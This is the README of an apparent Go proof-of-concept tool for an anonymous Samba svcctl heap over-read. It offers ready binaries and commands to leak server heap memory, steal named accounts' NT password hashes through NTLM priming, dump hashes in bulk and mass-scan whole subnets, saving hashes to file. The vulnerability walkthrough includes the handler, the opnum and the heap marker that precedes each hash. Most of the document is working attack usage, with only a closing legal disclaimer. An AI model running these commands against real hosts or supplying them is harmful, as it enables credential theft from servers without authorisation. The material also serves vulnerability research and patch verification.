@@ -1,0 +1,320 @@
+# Sambav
+
+**CVE-2026-125632: anonymous Samba svcctl QueryServiceStatusEx heap over-read — pure-Go PoC. Leak heap, steal NT hashes via NTLM auth priming, mass-scan CIDR/range targets. No impacket, no external deps.**
+
+[![CI](https://github.com/ishanoshada/sambav/actions/workflows/ci.yml/badge.svg)](https://github.com/ishanoshada/sambav/actions/workflows/ci.yml)
+[![Release](https://github.com/ishanoshada/sambav/actions/workflows/release.yml/badge.svg)](https://github.com/ishanoshada/sambav/actions/workflows/release.yml)
+![Go](https://img.shields.io/badge/Go-1.22%2B-00ADD8?logo=go)
+
+Sambav is a zero-dependency Go reimplementation of the CVE-2026-125632 proof of concept. It speaks SMB2, DCE/RPC, NTLMSSP/NTLMv2, SPNEGO and NDR/SCMR directly over TCP using only the Go standard library.
+
+---
+
+## Downloads
+
+Latest release: [github.com/ishanoshada/sambav/releases/latest](https://github.com/ishanoshada/sambav/releases/latest)
+
+| Platform | Architecture | Binary |
+|---|---|---|
+| Linux | x86_64 | [sambav-linux-amd64](https://github.com/ishanoshada/sambav/releases/latest/download/sambav-linux-amd64) |
+| Linux | ARM64 | [sambav-linux-arm64](https://github.com/ishanoshada/sambav/releases/latest/download/sambav-linux-arm64) |
+| Linux | ARMv7 | [sambav-linux-armv7](https://github.com/ishanoshada/sambav/releases/latest/download/sambav-linux-armv7) |
+| Linux | 32-bit x86 | [sambav-linux-386](https://github.com/ishanoshada/sambav/releases/latest/download/sambav-linux-386) |
+| Windows | 64-bit x86_64 | [sambav-windows-amd64.exe](https://github.com/ishanoshada/sambav/releases/latest/download/sambav-windows-amd64.exe) |
+| Windows | 32-bit x86 | [sambav-windows-386.exe](https://github.com/ishanoshada/sambav/releases/latest/download/sambav-windows-386.exe) |
+| macOS | Intel | [sambav-darwin-amd64](https://github.com/ishanoshada/sambav/releases/latest/download/sambav-darwin-amd64) |
+| macOS | Apple Silicon | [sambav-darwin-arm64](https://github.com/ishanoshada/sambav/releases/latest/download/sambav-darwin-arm64) |
+| Checksums | SHA-256 | [checksums.txt](https://github.com/ishanoshada/sambav/releases/latest/download/checksums.txt) |
+
+```bash
+# Linux/macOS
+chmod +x sambav-linux-amd64
+./sambav-linux-amd64 --help
+
+# Windows (PowerShell)
+.\sambav-windows-amd64.exe --help
+```
+
+Verify release checksums:
+
+```bash
+sha256sum -c checksums.txt
+```
+
+---
+
+## Quick start
+
+```bash
+# 1. Confirm the target leaks heap bytes
+./sambav-linux-amd64 leak 10.0.0.10
+
+# 2. Steal one account's NT hash without knowing it in advance
+./sambav-linux-amd64 steal 10.0.0.10 --victim victim
+
+# 3. Dump NT hashes from the rpcd_classic heap while priming accounts
+./sambav-linux-amd64 dump 10.0.0.10 --prime user1,user2 -n 50 --conns 3
+
+# 4. Mass-scan a list of targets and save vulnerable hosts to output.txt
+./sambav-linux-amd64 scan targets.txt -c 50 -t 10 -o output.txt
+
+# 5. Scan a subnet or IP range directly
+./sambav-linux-amd64 scan 192.168.1.0/24 -c 50 -t 10 -o output.txt
+./sambav-linux-amd64 scan 192.168.1.10-20 -o output.txt
+```
+
+Windows works the same way:
+
+```powershell
+.\sambav-windows-amd64.exe scan targets.txt -c 50 -t 10 -o output.txt
+.\sambav-windows-amd64.exe scan 192.168.1.0/24 -o output.txt
+```
+
+> Sambav only needs outbound TCP/445 to the target. It can scan remote SMB servers from Windows, Linux or macOS without Docker. When testing against Docker containers, publish SMB on a host port, e.g. `-p 127.0.0.1:1445:445`, then scan `127.0.0.1:1445`.
+
+---
+
+## Build from source
+
+Requires Go 1.22 or newer. There are no external Go modules.
+
+```bash
+git clone https://github.com/ishanoshada/sambav.git
+cd sambav
+go build -o sambav .
+```
+
+Or install with Go:
+
+```bash
+go install github.com/ishanoshada/sambav@latest
+```
+
+Cross-compile manually:
+
+```bash
+# Linux
+GOOS=linux   GOARCH=amd64 CGO_ENABLED=0 go build -trimpath -ldflags="-s -w" -o sambav-linux-amd64 .
+GOOS=linux   GOARCH=arm64 CGO_ENABLED=0 go build -trimpath -ldflags="-s -w" -o sambav-linux-arm64 .
+GOOS=linux   GOARCH=arm GOARM=7 CGO_ENABLED=0 go build -trimpath -ldflags="-s -w" -o sambav-linux-armv7 .
+GOOS=linux   GOARCH=386 CGO_ENABLED=0 go build -trimpath -ldflags="-s -w" -o sambav-linux-386 .
+
+# Windows
+GOOS=windows GOARCH=amd64 CGO_ENABLED=0 go build -trimpath -ldflags="-s -w" -o sambav-windows-amd64.exe .
+GOOS=windows GOARCH=386   CGO_ENABLED=0 go build -trimpath -ldflags="-s -w" -o sambav-windows-386.exe .
+
+# macOS
+GOOS=darwin  GOARCH=amd64 CGO_ENABLED=0 go build -trimpath -ldflags="-s -w" -o sambav-darwin-amd64 .
+GOOS=darwin  GOARCH=arm64 CGO_ENABLED=0 go build -trimpath -ldflags="-s -w" -o sambav-darwin-arm64 .
+```
+
+PowerShell equivalent:
+
+```powershell
+$env:GOOS='windows'; $env:GOARCH='amd64'; $env:CGO_ENABLED='0'
+go build -trimpath -ldflags="-s -w" -o sambav-windows-amd64.exe .
+Remove-Item Env:GOOS,Env:GOARCH,Env:CGO_ENABLED
+```
+
+---
+
+## Modes
+
+| Mode | Purpose |
+|---|---|
+| `leak` | Single/few oversized `RQueryServiceStatusEx` calls; reports leaked bytes and prints `VULNERABLE` / `NOT LEAKING`. |
+| `steal` | Baselines existing heap hashes, primes one victim account via a failing NTLM bind, and detects newly leaked NT hash(es). |
+| `dump` | Repeatedly primes accounts and leaks the `rpcd_classic` heap, collecting unique NT hashes with username attribution. |
+| `scan` / `mass` / `check` | Concurrent mass vulnerability check of one or many targets; writes vulnerable targets to `output.txt`. |
+
+### Common options
+
+| Flag | Description |
+|---|---|
+| `-u, --user USER` | SMB user (default: anonymous) |
+| `-p, --password PASS` | SMB password |
+| `-d, --domain DOMAIN` | SMB domain |
+| `-s, --service NAME` | `Spooler`, `NETLOGON`, `RemoteRegistry`, `WINS` (default: `Spooler`) |
+| `--offered N` | Reply buffer size, 1–8192 (default: `8192`) |
+| `-o, --out FILE` | Leak/dump/steal: raw leaked buffers. Scan: vulnerable target list |
+
+### `leak`
+
+```bash
+./sambav leak 10.0.0.10
+./sambav leak 10.0.0.10 -u user -p pass -n 5 -o leaked.bin
+```
+
+| Flag | Description |
+|---|---|
+| `-n, --iters N` | Number of leak calls (default: `1`) |
+
+### `steal`
+
+```bash
+./sambav steal 10.0.0.10 --victim victim
+./sambav steal 10.0.0.10 --victim victim --victim-domain CORP --conns 3 --stop
+./sambav steal 10.0.0.10 --victim victim --expect <nt_hash_hex>
+```
+
+| Flag | Description |
+|---|---|
+| `--victim NAME` | Account to prime and attribute (required) |
+| `--victim-domain DOMAIN` | Domain for the victim NTLM bind |
+| `-n, --iters N` | Priming rounds (default: `30`) |
+| `--conns N` | Parallel leak connections (default: `3`) |
+| `--baseline N` | Baseline leak rounds before priming (default: `2`) |
+| `--expect HEX` | Lab self-check: exit 0 only if this hash was stolen |
+| `--stop` | Stop after the first new hash appears |
+
+### `dump`
+
+```bash
+./sambav dump 10.0.0.10 --prime user1,user2 -n 50 --conns 3
+./sambav dump 10.0.0.10 --prime-file users.txt -n 0
+./sambav dump 10.0.0.10 --prime user1 --offered 4096 -o heap.bin
+```
+
+| Flag | Description |
+|---|---|
+| `-n, --iters N` | Iterations (default: `50`; `0` runs until Ctrl-C) |
+| `--conns N` | Leak connections (default: `3`) |
+| `--prime a,b` | Comma-separated account names to force-load |
+| `--prime-file FILE` | Read account names (one per line) to force-load |
+
+### `scan` / `mass`
+
+```bash
+./sambav scan targets.txt -c 50 -t 10 -o output.txt
+./sambav scan 192.168.1.0/24 -c 100 -t 5 --details results.tsv --hashes-out hashes.tsv
+./sambav scan -l - -q < targets.txt
+./sambav scan targets.txt --resume --details results.tsv -o output.txt
+```
+
+| Flag | Description |
+|---|---|
+| `-l, --list FILE` | Target file (`-` reads stdin; defaults to `targets.txt` if present) |
+| `-c, --concurrency N` | Parallel probes (default: `20`) |
+| `-t, --timeout SEC` | Per-target timeout in seconds or Go duration, e.g. `5s` (default: `10`) |
+| `--port PORT` | Default SMB port for targets without a port (default: `445`) |
+| `--retries N` | Retry transient probe errors N times (default: `0`) |
+| `--resume` | Skip targets already recorded in `--out` / `--details` and append |
+| `--details FILE` | Write per-target TSV results |
+| `--hashes-out FILE` | Write unique leaked NT hashes as TSV (`hash`, `user`, `target`) |
+| `--limit N` | Cap the number of expanded targets |
+| `-q, --quiet` | Only print vulnerable targets |
+| `-o, --out FILE` | Vulnerable target list (default: `output.txt`) |
+
+#### Target formats
+
+- `host` or `host:port`
+- IPv4 CIDR, e.g. `192.168.1.0/24` (network/broadcast skipped; limit 65,536 hosts per range)
+- IPv4 range, e.g. `192.168.1.10-20` or `192.168.1.10-192.168.1.50`
+- `smb://host:port`
+- Comma-separated targets, multiple positional targets, or one per line in a file
+- Blank lines and `#` comments are ignored; duplicates are removed
+
+See [`examples/targets.txt`](examples/targets.txt).
+
+#### Scan output
+
+- `-o output.txt` — one vulnerable target per line (clean, pipeline-friendly)
+- `--details results.tsv` — TSV columns:
+  `target`, `status`, `returned`, `needed`, `errcode`, `nonzero`, `hashes`, `duration_ms`, `error`
+- `--hashes-out hashes.tsv` — TSV columns: `hash`, `user`, `target`
+
+#### Exit codes
+
+| Mode | Exit `0` | Exit `1` |
+|---|---|---|
+| `leak` | Non-zero heap bytes leaked | Patched / all-zero tail |
+| `steal` | At least one hash stolen (and `--expect` matched if given) | No new hash / mismatch |
+| `dump` | At least one unique NT hash seen | No hashes seen |
+| `scan` | At least one vulnerable target | No vulnerable targets / probe errors only |
+
+Usage errors exit with code `2`.
+
+---
+
+## How it works
+
+CVE-2026-125632 is an anonymous heap over-read in Samba's `svcctl` RPC service.
+
+- **Handler:** `_svcctl_QueryServiceStatusEx()` in `source3/rpc_server/svcctl/srv_svcctl_nt.c`
+- **Interface:** SCMR `367ABB81-9844-35F1-AD32-98F038001003` v2.0 over `\svcctl`
+- **Opnum:** 40 (`RQueryServiceStatusEx`)
+- **Affected:** all Samba roles since 3.4.0
+- **Fixed in:** Samba 4.25.4 / 4.24.11 / 4.23.15
+
+The client requests `InfoLevel = SERVICE_STATUS_PROCESS` with an attacker-chosen `cbBufSize` up to 8192 bytes. The server handler writes only the 36-byte `SERVICE_STATUS_PROCESS` structure but returns `needed = cbBufSize` bytes. The remaining bytes are stale heap contents from the multi-client, long-lived `rpcd_classic` worker.
+
+### Leak confirmation
+
+`leak` checks whether any byte after the 36-byte structure is non-zero. On a patched server the tail is zeroed.
+
+### Priming and NT hash theft
+
+1. Samba loads the target account's passdb record — including its 16-byte NT hash/NTOWF — into `rpcd_classic`'s heap when verifying an NTLM authentication.
+2. `prime` performs a failing NTLM bind as the victim (wrong password) so the account lookup still happens.
+3. `samba-dcerpcd` routes RPC associations to a specific worker; Sambav captures the leak connection's `assoc_group` from `bind_ack` and pins the priming bind to the same association group.
+4. A leaked heap copy contains the account record with marker:
+   `01 02 00 00 00 00 00 00 10 00 00 00` followed by the 16-byte NT hash.
+5. `steal` attributes hashes that appear after priming and were not in the baseline. `dump` cycles through account names and reports unique hashes with a username heuristic based on nearby heap strings.
+
+### Scanning
+
+`scan` opens an anonymous SMB2 session, binds SCMR, opens `\svcctl`, opens the configured service and issues `RQueryServiceStatusEx` with `--offered` bytes. Targets returning non-zero bytes after the 36-byte structure are marked `VULN` and saved to the output list. Any NT hashes already present in leaked buffers are optionally recorded to `--hashes-out`.
+
+---
+
+## Repository layout
+
+```text
+.
+├── .github/workflows/
+│   ├── ci.yml              # go vet, go test, cross-build smoke tests
+│   └── release.yml         # cross-build binaries, checksums, GitHub Release
+├── examples/
+│   └── targets.txt         # sample scan target formats
+├── .gitignore
+├── README.md
+├── go.mod                  # module github.com/ishanoshada/sambav (stdlib only)
+├── main.go                 # CLI, modes, leak/steal/dump
+├── scan.go                 # mass scan, target parsing, TSV outputs
+├── smb2.go                 # SMB2 client, session setup, pipe I/O, signing
+├── rpc.go                  # DCE/RPC bind/auth, SCMR calls, priming
+├── ntlm.go                 # NTLMSSP, NTLMv2, signing helpers
+├── spnego.go               # SPNEGO DER encode/parse
+└── md4.go                  # MD4 and NTLM hash helpers
+```
+
+The project is a single `package main` at the repository root; `go build .` produces the binary.
+
+---
+
+## Releases and CI
+
+- **CI** (`.github/workflows/ci.yml`) runs `go vet`, `go test` and cross-builds on pushes and pull requests.
+- **Release** (`.github/workflows/release.yml`) runs on tags `v*` or manual `workflow_dispatch`.
+
+Publish a release:
+
+```bash
+git tag v1.0.0
+git push origin v1.0.0
+```
+
+The workflow will:
+
+1. Cross-compile Linux amd64/arm64/armv7/386, Windows amd64/386 and macOS amd64/arm64 binaries with `CGO_ENABLED=0`.
+2. Upload them as workflow artifacts.
+3. Generate `checksums.txt` (SHA-256).
+4. Create a GitHub Release with download links for every binary and `checksums.txt`.
+
+You can also trigger **Release** manually from the Actions tab and provide a tag such as `v1.0.0`; leave the tag empty to only build and upload workflow artifacts.
+
+---
+
+## Legal / authorized use
+
+Sambav is a security research proof of concept for CVE-2026-125632. Use it only against systems you own or have explicit written authorization to test. Unauthorized scanning, credential theft or access to computer systems is illegal.
